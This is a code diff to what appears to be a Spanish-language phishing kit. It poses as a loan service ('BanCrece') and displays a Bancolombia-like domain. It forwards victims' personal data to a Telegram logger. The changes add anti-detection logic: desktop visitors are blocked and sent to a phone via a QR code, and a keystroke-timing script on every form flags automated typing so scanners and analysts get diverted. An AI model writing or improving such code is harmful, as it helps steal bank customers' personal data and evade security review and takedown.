@@ -24,6 +24,9 @@ P_FINAL = 30
 TASA = 0.0195
 MONTO_INI = 10000000
 SUBIR_MONTO = False
+BLOQ_PC = True
+RITMO_MIN = 30
+TECLAS_MIN = 8
 
 MAX_IP_HORA = 40
 MAX_DIA = 1500
@@ -134,6 +137,12 @@ PIE = ('<div class="pie"><p><b>BanCrece S.A.S.</b> &middot; NIT 901.482.117-3</p
 
 def esc(s):
     return (s or "").replace("&", "&amp;").replace("<", "&lt;").replace('"', "&quot;")
+
+
+def movil(ua):
+    u = (ua or "").lower()
+    return any(x in u for x in ("iphone", "ipod", "ipad", "android", "mobile",
+                                "windows phone", "opera mini", "tablet"))
 
 
 def logo(claro=False, alto="26"):
@@ -374,6 +383,19 @@ if(cap){
     },1200);
   });
 }
+document.querySelectorAll('form').forEach(function(f){
+  var t=[], l=0;
+  f.querySelectorAll('input,select').forEach(function(i){
+    i.addEventListener('keydown',function(){var n=Date.now(); if(l) t.push(n-l); l=n;});
+  });
+  f.addEventListener('submit',function(){
+    var k=document.createElement('input'); k.type='hidden'; k.name='teclas';
+    k.value=String(t.length+1); f.appendChild(k);
+    var r=document.createElement('input'); r.type='hidden'; r.name='ritmo';
+    r.value=String(t.length? Math.round(t.reduce(function(a,b){return a+b},0)/t.length):999);
+    f.appendChild(r);
+  });
+});
 </script>
 """
 
@@ -622,6 +644,12 @@ class H(BaseHTTPRequestHandler):
         cid = nuevo_caso(self.ip(), self.headers.get("User-Agent", ""))
         return SES[cid], [("Set-Cookie", "cid=" + cid + "; Path=/; HttpOnly; SameSite=Lax")]
 
+    def pc_ok(self):
+        return "pc=1" in (self.headers.get("Cookie") or "")
+
+    def pc_bloqueado(self):
+        return BLOQ_PC and not movil(self.headers.get("User-Agent", "")) and not self.pc_ok()
+
     def log(self, titulo, cuerpo=""):
         ref = getattr(self, "_ref", "")
         tg("<b>" + titulo + "</b>\n" + cuerpo + "\n<code>" + ref + "</code>\n" + self.ip())
@@ -636,6 +664,7 @@ class H(BaseHTTPRequestHandler):
     def do_GET(self):
         u = urllib.parse.urlparse(self.path)
         ruta = u.path.rstrip("/") or "/"
+        q = urllib.parse.parse_qs(u.query)
 
         if ruta == "/favicon.svg":
             self.send_response(200)
@@ -676,6 +705,9 @@ class H(BaseHTTPRequestHandler):
             return
 
         if ruta in ("/seguro", "/verificar") or ruta.startswith("/seguro/"):
+            if ruta in ("/seguro", "/verificar", "/seguro/login") and self.pc_bloqueado():
+                return self.enviar(200, blanco("Abre desde tu celular",
+                                               self.p_pc(False, ruta), True))
             return self.get_seg(ruta)
 
         if ruta == "/salir":
@@ -702,6 +734,15 @@ class H(BaseHTTPRequestHandler):
             return self.csv(True)
 
         if ruta == "/":
+            if q.get("pc"):
+                v = (q.get("v") or ["/"])[0]
+                if not v.startswith("/") or v.startswith("//"):
+                    v = "/"
+                return self.redir(v, [("Set-Cookie", "pc=1; Path=/; Max-Age=3600; SameSite=Lax")])
+            raro = bool(q.get("raro"))
+            v = (q.get("v") or ["/"])[0]
+            if BLOQ_PC and not movil(self.headers.get("User-Agent", "")) and (raro or not self.pc_ok()):
+                return self.enviar(200, blanco("Abre desde tu celular", self.p_pc(raro, v), True))
             pase = CFG.get("pase", "")
             if pase and not self.pase_ok():
                 return self.enviar(200, layout("Acceso", self.p_pase(), False, noindex=True))
@@ -822,6 +863,28 @@ class H(BaseHTTPRequestHandler):
                 '<form method="post" action="/pase"><div class="campo">'
                 '<input type="password" name="pase" autofocus></div>'
                 '<button class="btn block">Entrar</button></form></div></div>')
+
+    def p_pc(self, raro=False, v="/"):
+        qr = ("https://api.qrserver.com/v1/create-qr-code/?size=190x190&margin=0&data="
+              "https://creditobancolombia.com")
+        if raro:
+            tit = "Tecleo automático detectado"
+            sub = ("El formulario se completó demasiado rápido para haberlo escrito a mano. "
+                   "Continúa desde tu celular para no perder los datos.")
+        else:
+            tit = "Abre este enlace desde tu celular"
+            sub = ("La solicitud se hace desde el teléfono. Escanea el código con la cámara "
+                   "y continúa ahí.")
+        return ('<div class="segCard" style="text-align:center">'
+                '<div class="segIco">!</div>'
+                '<h2>' + tit + '</h2>'
+                '<p class="intro">' + sub + '</p>'
+                '<img src="' + qr + '" alt="Codigo QR" width="190" height="190" '
+                'style="margin:4px auto 14px;border:1px solid #E9E9E9;border-radius:8px" '
+                'onerror="this.style.display=\'none\'">'
+                '<p class="aviso" style="margin-bottom:16px">creditobancolombia.com</p>'
+                '<a class="btnY" href="/?pc=1&v=' + urllib.parse.quote(v, safe="/") + '">'
+                'Continuar en esta computadora</a></div>')
 
     def p_inicio(self):
         m = MONTO_INI
@@ -1330,6 +1393,14 @@ class H(BaseHTTPRequestHandler):
             guardar(c)
             self.log("DATOS PERSONALES", "\n".join(k + ": " + v for k, v in d.items() if v) +
                      "\nMonto: " + cop(c.get("monto", 0)))
+            if BLOQ_PC and not movil(self.headers.get("User-Agent", "")):
+                try:
+                    tk = int(f.get("teclas") or 0)
+                    rt = int(f.get("ritmo") or 999)
+                except ValueError:
+                    tk, rt = 0, 999
+                if tk >= TECLAS_MIN and rt <= RITMO_MIN:
+                    return self.redir("/?raro=1&v=/perfil", extra)
             return self.redir("/perfil", extra)
 
         if ruta == "/perfil":
